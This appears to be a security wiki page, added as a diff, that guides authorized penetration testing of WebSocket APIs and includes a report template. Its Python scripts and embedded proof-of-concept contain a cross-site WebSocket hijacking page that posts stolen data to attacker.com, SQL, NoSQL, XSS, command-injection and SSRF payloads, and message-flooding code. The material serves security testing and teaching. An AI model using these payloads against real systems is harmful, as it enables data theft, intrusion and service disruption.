@@ -1,0 +1,465 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing WebSocket API Security | risks.dev</title>
+<meta name="description" content="Tests WebSocket API implementations for missing upgrade-handshake authentication, Cross-Site WebSocket Hijacking (CSWSH), message injection,...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-websocket-api-security">
+<meta property="og:title" content="Testing WebSocket API Security | risks.dev">
+<meta property="og:description" content="Tests WebSocket API implementations for missing upgrade-handshake authentication, Cross-Site WebSocket Hijacking (CSWSH), message injection,...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-websocket-api-security">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/api-security">API security</a></nav>
+<h1>Testing WebSocket API Security</h1>
+<p class="lead">Tests WebSocket API implementations for missing upgrade-handshake authentication, Cross-Site WebSocket Hijacking (CSWSH), message injection, insufficient input validation, message-flooding DoS, and information leakage, using Burp Suite's WebSocket interception and the wscat CLI to craft malicious payloads. Use for real-time API penetration testing or CSWSH/authorization-bypass assessments on WebSocket channels.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Assessing real-time communication APIs that use WebSocket (ws://) or Secure WebSocket (wss://) protocols</li>
+<li>Testing for Cross-Site WebSocket Hijacking (CSWSH) where an attacker&#39;s page connects to a legitimate WebSocket server</li>
+<li>Evaluating authentication and authorization enforcement on WebSocket connections and messages</li>
+<li>Testing input validation on WebSocket message payloads for injection vulnerabilities</li>
+<li>Assessing WebSocket implementations for denial-of-service through message flooding or oversized frames</li>
+</ul>
+<p><strong>Do not use</strong> without written authorization. WebSocket testing may disrupt real-time services and affect other connected users.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization specifying the WebSocket endpoint and testing scope</li>
+<li>Burp Suite Professional with WebSocket interception capability</li>
+<li>Python 3.10+ with <code>websockets</code> and <code>asyncio</code> libraries</li>
+<li>Browser developer tools for observing WebSocket handshakes and frames</li>
+<li>wscat CLI tool for manual WebSocket interaction: <code>npm install -g wscat</code></li>
+<li>Knowledge of the WebSocket subprotocol in use (JSON-RPC, STOMP, custom)</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-websocket-endpoint-discovery-and-handshake-analysis">Step 1: WebSocket Endpoint Discovery and Handshake Analysis</h3>
+<pre tabindex="0"><code>import asyncio
+import websockets
+import json
+import ssl
+import time
+
+WS_URL = &quot;wss://target-api.example.com/ws&quot;
+AUTH_TOKEN = &quot;Bearer &lt;token&gt;&quot;
+
+# Capture and analyze the WebSocket handshake
+async def analyze_handshake():
+    &quot;&quot;&quot;Analyze WebSocket upgrade request and response headers.&quot;&quot;&quot;
+    try:
+        async with websockets.connect(
+            WS_URL,
+            extra_headers={&quot;Authorization&quot;: AUTH_TOKEN},
+            ssl=ssl.create_default_context()
+        ) as ws:
+            print(f&quot;Connected to: {WS_URL}&quot;)
+            print(f&quot;Protocol: {ws.subprotocol}&quot;)
+            print(f&quot;Extensions: {ws.extensions}&quot;)
+
+            # Send a test message
+            test_msg = json.dumps({&quot;type&quot;: &quot;ping&quot;})
+            await ws.send(test_msg)
+            response = await asyncio.wait_for(ws.recv(), timeout=5)
+            print(f&quot;Server response: {response}&quot;)
+
+            return True
+    except websockets.exceptions.InvalidStatusCode as e:
+        print(f&quot;Connection rejected: {e.status_code}&quot;)
+        return False
+    except Exception as e:
+        print(f&quot;Connection error: {e}&quot;)
+        return False
+
+asyncio.run(analyze_handshake())</code></pre>
+<h3 id="s-step-2-authentication-and-authorization-testing">Step 2: Authentication and Authorization Testing</h3>
+<pre tabindex="0"><code>async def test_ws_authentication():
+    &quot;&quot;&quot;Test if WebSocket requires authentication.&quot;&quot;&quot;
+    results = []
+
+    # Test 1: Connect without any authentication
+    try:
+        async with websockets.connect(WS_URL) as ws:
+            await ws.send(json.dumps({&quot;type&quot;: &quot;get_user_data&quot;}))
+            resp = await asyncio.wait_for(ws.recv(), timeout=5)
+            results.append({
+                &quot;test&quot;: &quot;No authentication&quot;,
+                &quot;status&quot;: &quot;VULNERABLE&quot;,
+                &quot;response&quot;: resp[:200]
+            })
+            print(f&quot;[VULN] WebSocket accessible without authentication&quot;)
+    except websockets.exceptions.InvalidStatusCode:
+        results.append({&quot;test&quot;: &quot;No authentication&quot;, &quot;status&quot;: &quot;SECURE&quot;})
+    except Exception as e:
+        results.append({&quot;test&quot;: &quot;No authentication&quot;, &quot;status&quot;: f&quot;ERROR: {e}&quot;})
+
+    # Test 2: Connect with invalid token
+    try:
+        async with websockets.connect(WS_URL,
+            extra_headers={&quot;Authorization&quot;: &quot;Bearer invalid_token&quot;}) as ws:
+            await ws.send(json.dumps({&quot;type&quot;: &quot;get_user_data&quot;}))
+            resp = await asyncio.wait_for(ws.recv(), timeout=5)
+            results.append({
+                &quot;test&quot;: &quot;Invalid token&quot;,
+                &quot;status&quot;: &quot;VULNERABLE&quot;,
+                &quot;response&quot;: resp[:200]
+            })
+    except websockets.exceptions.InvalidStatusCode:
+        results.append({&quot;test&quot;: &quot;Invalid token&quot;, &quot;status&quot;: &quot;SECURE&quot;})
+    except Exception as e:
+        results.append({&quot;test&quot;: &quot;Invalid token&quot;, &quot;status&quot;: f&quot;ERROR: {e}&quot;})
+
+    # Test 3: Connect with expired token
+    expired_token = &quot;Bearer eyJhbGciOiJIUzI1NiJ9.eyJleHAiOjE2MDAwMDAwMDB9.expired&quot;
+    try:
+        async with websockets.connect(WS_URL,
+            extra_headers={&quot;Authorization&quot;: expired_token}) as ws:
+            await ws.send(json.dumps({&quot;type&quot;: &quot;get_user_data&quot;}))
+            resp = await asyncio.wait_for(ws.recv(), timeout=5)
+            results.append({&quot;test&quot;: &quot;Expired token&quot;, &quot;status&quot;: &quot;VULNERABLE&quot;})
+    except (websockets.exceptions.InvalidStatusCode, Exception):
+        results.append({&quot;test&quot;: &quot;Expired token&quot;, &quot;status&quot;: &quot;SECURE&quot;})
+
+    # Test 4: Token in query parameter (leakage risk)
+    try:
+        async with websockets.connect(f&quot;{WS_URL}?token={AUTH_TOKEN}&quot;) as ws:
+            await ws.send(json.dumps({&quot;type&quot;: &quot;ping&quot;}))
+            resp = await asyncio.wait_for(ws.recv(), timeout=5)
+            results.append({
+                &quot;test&quot;: &quot;Token in URL&quot;,
+                &quot;status&quot;: &quot;INFO - Token accepted in query parameter (may leak in logs)&quot;
+            })
+    except Exception:
+        results.append({&quot;test&quot;: &quot;Token in URL&quot;, &quot;status&quot;: &quot;REJECTED&quot;})
+
+    for r in results:
+        print(f&quot;  [{r['status'][:10]}] {r['test']}&quot;)
+
+    return results
+
+asyncio.run(test_ws_authentication())</code></pre>
+<h3 id="s-step-3-cross-site-websocket-hijacking-cswsh-testing">Step 3: Cross-Site WebSocket Hijacking (CSWSH) Testing</h3>
+<pre tabindex="0"><code>async def test_cswsh():
+    &quot;&quot;&quot;Test for Cross-Site WebSocket Hijacking vulnerability.&quot;&quot;&quot;
+    # CSWSH occurs when the WebSocket server does not validate the Origin header
+    # An attacker's website can connect to the legitimate WebSocket and steal data
+
+    origins_to_test = [
+        None,                                    # No Origin header
+        &quot;https://evil.com&quot;,                      # Attacker domain
+        &quot;https://target-api.example.com.evil.com&quot;,  # Subdomain confusion
+        &quot;null&quot;,                                  # Null origin (sandboxed iframe)
+        &quot;https://target-api.example.com&quot;,        # Legitimate origin
+        &quot;http://target-api.example.com&quot;,         # HTTP downgrade
+    ]
+
+    print(&quot;=== CSWSH Testing ===\n&quot;)
+    for origin in origins_to_test:
+        try:
+            headers = {&quot;Authorization&quot;: AUTH_TOKEN}
+            if origin:
+                headers[&quot;Origin&quot;] = origin
+
+            async with websockets.connect(WS_URL, extra_headers=headers) as ws:
+                # Try to receive data that should be restricted
+                await ws.send(json.dumps({&quot;type&quot;: &quot;get_messages&quot;}))
+                resp = await asyncio.wait_for(ws.recv(), timeout=5)
+
+                if origin and origin != &quot;https://target-api.example.com&quot;:
+                    print(f&quot;[CSWSH] Origin '{origin}' -&gt; ACCEPTED (data received)&quot;)
+                else:
+                    print(f&quot;[OK] Origin '{origin}' -&gt; Accepted (legitimate)&quot;)
+        except websockets.exceptions.InvalidStatusCode as e:
+            print(f&quot;[BLOCKED] Origin '{origin}' -&gt; Rejected ({e.status_code})&quot;)
+        except Exception as e:
+            print(f&quot;[ERROR] Origin '{origin}' -&gt; {e}&quot;)
+
+asyncio.run(test_cswsh())
+
+# PoC HTML page for CSWSH exploitation
+CSWSH_POC = &quot;&quot;&quot;
+&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+&lt;head&gt;&lt;title&gt;CSWSH PoC&lt;/title&gt;&lt;/head&gt;
+&lt;body&gt;
+&lt;script&gt;
+// This page, hosted on attacker.com, connects to the target WebSocket
+// If the server doesn't validate Origin, the victim's browser will
+// send cookies/credentials and the attacker receives the data
+
+var ws = new WebSocket(&quot;wss://target-api.example.com/ws&quot;);
+
+ws.onopen = function() {
+    console.log(&quot;Connected to target WebSocket&quot;);
+    ws.send(JSON.stringify({type: &quot;get_messages&quot;}));
+    ws.send(JSON.stringify({type: &quot;get_user_data&quot;}));
+};
+
+ws.onmessage = function(event) {
+    console.log(&quot;Stolen data:&quot;, event.data);
+    // Exfiltrate to attacker server
+    fetch(&quot;https://attacker.com/collect&quot;, {
+        method: &quot;POST&quot;,
+        body: event.data
+    });
+};
+&lt;/script&gt;
+&lt;p&gt;Loading... (CSWSH attack in progress)&lt;/p&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+&quot;&quot;&quot;</code></pre>
+<h3 id="s-step-4-websocket-message-injection-testing">Step 4: WebSocket Message Injection Testing</h3>
+<pre tabindex="0"><code>async def test_ws_injection():
+    &quot;&quot;&quot;Test WebSocket messages for injection vulnerabilities.&quot;&quot;&quot;
+
+    INJECTION_PAYLOADS = {
+        &quot;sql&quot;: [
+            {&quot;type&quot;: &quot;search&quot;, &quot;query&quot;: &quot;' OR '1'='1&quot;},
+            {&quot;type&quot;: &quot;search&quot;, &quot;query&quot;: &quot;'; DROP TABLE messages;--&quot;},
+            {&quot;type&quot;: &quot;get_message&quot;, &quot;id&quot;: &quot;1 UNION SELECT username,password FROM users--&quot;},
+        ],
+        &quot;nosql&quot;: [
+            {&quot;type&quot;: &quot;search&quot;, &quot;query&quot;: {&quot;$ne&quot;: &quot;&quot;}},
+            {&quot;type&quot;: &quot;get_user&quot;, &quot;filter&quot;: {&quot;$gt&quot;: &quot;&quot;}},
+        ],
+        &quot;xss&quot;: [
+            {&quot;type&quot;: &quot;send_message&quot;, &quot;content&quot;: &quot;&lt;script&gt;alert('xss')&lt;/script&gt;&quot;},
+            {&quot;type&quot;: &quot;send_message&quot;, &quot;content&quot;: &quot;&lt;img src=x onerror=alert(1)&gt;&quot;},
+            {&quot;type&quot;: &quot;update_name&quot;, &quot;name&quot;: &quot;Test&lt;script&gt;document.location='https://evil.com'&lt;/script&gt;&quot;},
+        ],
+        &quot;command&quot;: [
+            {&quot;type&quot;: &quot;process&quot;, &quot;file&quot;: &quot;test; cat /etc/passwd&quot;},
+            {&quot;type&quot;: &quot;convert&quot;, &quot;input&quot;: &quot;test | id&quot;},
+        ],
+        &quot;ssrf&quot;: [
+            {&quot;type&quot;: &quot;load_url&quot;, &quot;url&quot;: &quot;http://169.254.169.254/latest/meta-data/&quot;},
+            {&quot;type&quot;: &quot;webhook&quot;, &quot;callback&quot;: &quot;http://localhost:6379/&quot;},
+        ],
+        &quot;overflow&quot;: [
+            {&quot;type&quot;: &quot;send_message&quot;, &quot;content&quot;: &quot;A&quot; * 100000},
+            {&quot;type&quot;: &quot;search&quot;, &quot;query&quot;: &quot;B&quot; * 1000000},
+        ],
+    }
+
+    async with websockets.connect(WS_URL,
+        extra_headers={&quot;Authorization&quot;: AUTH_TOKEN}) as ws:
+
+        for category, payloads in INJECTION_PAYLOADS.items():
+            for payload in payloads:
+                try:
+                    await ws.send(json.dumps(payload))
+                    resp = await asyncio.wait_for(ws.recv(), timeout=5)
+
+                    # Analyze response for injection indicators
+                    resp_lower = resp.lower()
+                    indicators = []
+                    if any(kw in resp_lower for kw in [&quot;sql&quot;, &quot;syntax&quot;, &quot;mysql&quot;, &quot;postgresql&quot;]):
+                        indicators.append(&quot;SQL error&quot;)
+                    if any(kw in resp_lower for kw in [&quot;root:&quot;, &quot;uid=&quot;, &quot;etc/passwd&quot;]):
+                        indicators.append(&quot;Command output&quot;)
+                    if any(kw in resp_lower for kw in [&quot;ami-id&quot;, &quot;instance-id&quot;, &quot;metadata&quot;]):
+                        indicators.append(&quot;SSRF data&quot;)
+                    if &quot;script&quot; in resp_lower and &quot;xss&quot; not in category:
+                        indicators.append(&quot;Reflected XSS&quot;)
+
+                    if indicators:
+                        print(f&quot;[{category.upper()}] {json.dumps(payload)[:60]} -&gt; {indicators}&quot;)
+                    elif len(resp) &gt; 10000:
+                        print(f&quot;[OVERFLOW] Large response: {len(resp)} bytes&quot;)
+                except asyncio.TimeoutError:
+                    pass
+                except websockets.exceptions.ConnectionClosed:
+                    print(f&quot;[CRASH] Connection closed after {category} payload&quot;)
+                    # Reconnect
+                    break
+
+asyncio.run(test_ws_injection())</code></pre>
+<h3 id="s-step-5-denial-of-service-testing">Step 5: Denial-of-Service Testing</h3>
+<pre tabindex="0"><code>async def test_ws_dos():
+    &quot;&quot;&quot;Test WebSocket for DoS vulnerabilities.&quot;&quot;&quot;
+    print(&quot;=== WebSocket DoS Testing ===\n&quot;)
+
+    # Test 1: Message flooding
+    async def flood_test():
+        async with websockets.connect(WS_URL,
+            extra_headers={&quot;Authorization&quot;: AUTH_TOKEN}) as ws:
+            count = 0
+            start = time.time()
+            for i in range(10000):
+                try:
+                    await ws.send(json.dumps({&quot;type&quot;: &quot;ping&quot;, &quot;id&quot;: i}))
+                    count += 1
+                except websockets.exceptions.ConnectionClosed:
+                    break
+            elapsed = time.time() - start
+            print(f&quot;  Flood test: {count} messages in {elapsed:.1f}s ({count/elapsed:.0f} msg/s)&quot;)
+
+    await flood_test()
+
+    # Test 2: Large message
+    async def large_message_test():
+        sizes = [1024, 10240, 102400, 1024000, 10240000]  # 1KB to 10MB
+        async with websockets.connect(WS_URL,
+            extra_headers={&quot;Authorization&quot;: AUTH_TOKEN},
+            max_size=20*1024*1024) as ws:
+            for size in sizes:
+                try:
+                    large_msg = json.dumps({&quot;type&quot;: &quot;data&quot;, &quot;payload&quot;: &quot;A&quot; * size})
+                    await ws.send(large_msg)
+                    resp = await asyncio.wait_for(ws.recv(), timeout=5)
+                    print(f&quot;  Large message ({size} bytes): Accepted&quot;)
+                except (websockets.exceptions.ConnectionClosed, asyncio.TimeoutError) as e:
+                    print(f&quot;  Large message ({size} bytes): Rejected/Disconnected&quot;)
+                    break
+
+    await large_message_test()
+
+    # Test 3: Connection exhaustion
+    async def connection_exhaustion():
+        connections = []
+        for i in range(100):
+            try:
+                ws = await websockets.connect(WS_URL,
+                    extra_headers={&quot;Authorization&quot;: AUTH_TOKEN})
+                connections.append(ws)
+            except Exception:
+                break
+        print(f&quot;  Connection exhaustion: {len(connections)} concurrent connections established&quot;)
+        for ws in connections:
+            await ws.close()
+
+    await connection_exhaustion()
+
+asyncio.run(test_ws_dos())</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>WebSocket</strong></td>
+<td>Full-duplex communication protocol over a single TCP connection, established via HTTP upgrade handshake</td>
+</tr>
+<tr>
+<td><strong>CSWSH</strong></td>
+<td>Cross-Site WebSocket Hijacking - an attack where a malicious website initiates a WebSocket connection to a legitimate server using the victim&#39;s browser credentials</td>
+</tr>
+<tr>
+<td><strong>Origin Validation</strong></td>
+<td>Server-side check of the Origin header during WebSocket handshake to prevent CSWSH by rejecting connections from unauthorized domains</td>
+</tr>
+<tr>
+<td><strong>WebSocket Frame</strong></td>
+<td>The basic unit of data in WebSocket communication, containing opcode, masking, payload length, and payload data</td>
+</tr>
+<tr>
+<td><strong>Upgrade Handshake</strong></td>
+<td>HTTP request with <code>Upgrade: websocket</code> and <code>Connection: Upgrade</code> headers that establishes the WebSocket connection</td>
+</tr>
+<tr>
+<td><strong>Message Flooding</strong></td>
+<td>Sending a large volume of WebSocket messages to exhaust server resources (memory, CPU, bandwidth)</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>Burp Suite Professional</strong>: Intercepts WebSocket handshakes and messages, allows message modification and replay</li>
+<li><strong>OWASP ZAP</strong>: WebSocket testing with message fuzzing, interception, and breakpoint capabilities</li>
+<li><strong>wscat</strong>: Command-line WebSocket client for manual testing: <code>wscat -c wss://target.com/ws -H &quot;Authorization: Bearer token&quot;</code></li>
+<li><strong>websocat</strong>: Advanced CLI WebSocket tool with proxy, broadcast, and scripting capabilities</li>
+<li><strong>Autobahn TestSuite</strong>: Comprehensive WebSocket protocol compliance and security testing framework</li>
+</ul>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-chat-application-websocket-security-assessment">Scenario: Chat Application WebSocket Security Assessment</h3>
+<p><strong>Context</strong>: A messaging application uses WebSocket for real-time chat. The WebSocket endpoint handles message delivery, typing indicators, read receipts, and user presence. Authentication is cookie-based.</p>
+<p><strong>Approach</strong>:</p>
+<ol>
+<li>Analyze the WebSocket handshake: connection established at <code>wss://chat.example.com/ws</code> with session cookie authentication</li>
+<li>Test CSWSH: WebSocket server does not validate the Origin header - an attacker&#39;s page can connect and receive the victim&#39;s messages</li>
+<li>Test authentication: WebSocket accepts connections with expired session cookies (session validation only at handshake, not for subsequent messages)</li>
+<li>Test authorization: User A can send messages to private channels they are not a member of by crafting the channel ID</li>
+<li>Test injection: Message content is stored without sanitization; XSS payload in message body executes in other users&#39; browsers</li>
+<li>Test message flooding: Server accepts 5000 messages per second without rate limiting, causing CPU spike</li>
+<li>Find that WebSocket messages include the sender&#39;s internal user ID, email, and IP address (information leakage)</li>
+</ol>
+<p><strong>Pitfalls</strong>:</p>
+<ul>
+<li>Not testing CSWSH because the application uses token-based authentication (cookies are automatically sent with WebSocket)</li>
+<li>Only testing the initial handshake authentication without verifying ongoing message authorization</li>
+<li>Missing injection vulnerabilities because payloads are in JSON WebSocket frames instead of HTTP parameters</li>
+<li>Not testing reconnection behavior (does the server re-validate authentication on reconnect?)</li>
+<li>Ignoring that WebSocket connections may bypass HTTP-level rate limiting and WAF rules</li>
+</ul>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Finding: Cross-Site WebSocket Hijacking Enables Real-Time Data Theft
+
+**ID**: API-WS-001
+**Severity**: High (CVSS 8.1)
+**Affected Endpoint**: wss://chat.example.com/ws
+
+**Description**:
+The WebSocket server does not validate the Origin header during the
+handshake. An attacker can host a malicious web page that opens a
+WebSocket connection to the chat server using the victim's session
+cookie. All messages, typing indicators, and presence data are
+forwarded to the attacker in real time.
+
+**Proof of Concept**:
+Host the CSWSH PoC page on attacker.com. When a logged-in user
+visits the page, the JavaScript establishes a WebSocket connection
+to the chat server. The server authenticates the connection using
+the victim's cookie and delivers all real-time chat data to the
+attacker's connection.
+
+**Impact**:
+Real-time interception of all private messages, presence data,
+and typing indicators for any user who visits the attacker's page.
+
+**Remediation**:
+1. Validate the Origin header against an allowlist of legitimate domains
+2. Implement CSRF tokens in the WebSocket handshake URL
+3. Use token-based authentication (Authorization header) instead of cookies for WebSocket
+4. Implement per-message authorization checks, not just connection-level authentication
+5. Add rate limiting on WebSocket message volume per connection</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/api-security">API security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-websocket-api-security</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1552.001, T1055, T1059</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-professional">Burp Suite Professional</a>, <a href="/wiki/security-tools#t-owasp-zap">OWASP ZAP</a>, <a href="/wiki/security-tools#t-wscat">wscat</a>, <a href="/wiki/security-tools#t-websocat">websocat</a>, <a href="/wiki/security-tools#t-autobahn-testsuite">Autobahn TestSuite</a></li>
+<li><a href="/skills/testing-websocket-api-security/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/exploiting-websocket-vulnerabilities">Exploiting WebSocket Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-api-injection-vulnerabilities">Exploiting API Injection Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/testing-api-authentication-weaknesses">Testing API Authentication Weaknesses</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/testing-oauth2-implementation-flaws">Testing OAuth2 Implementation Flaws</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/testing-mobile-api-authentication">Testing Mobile API Authentication</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
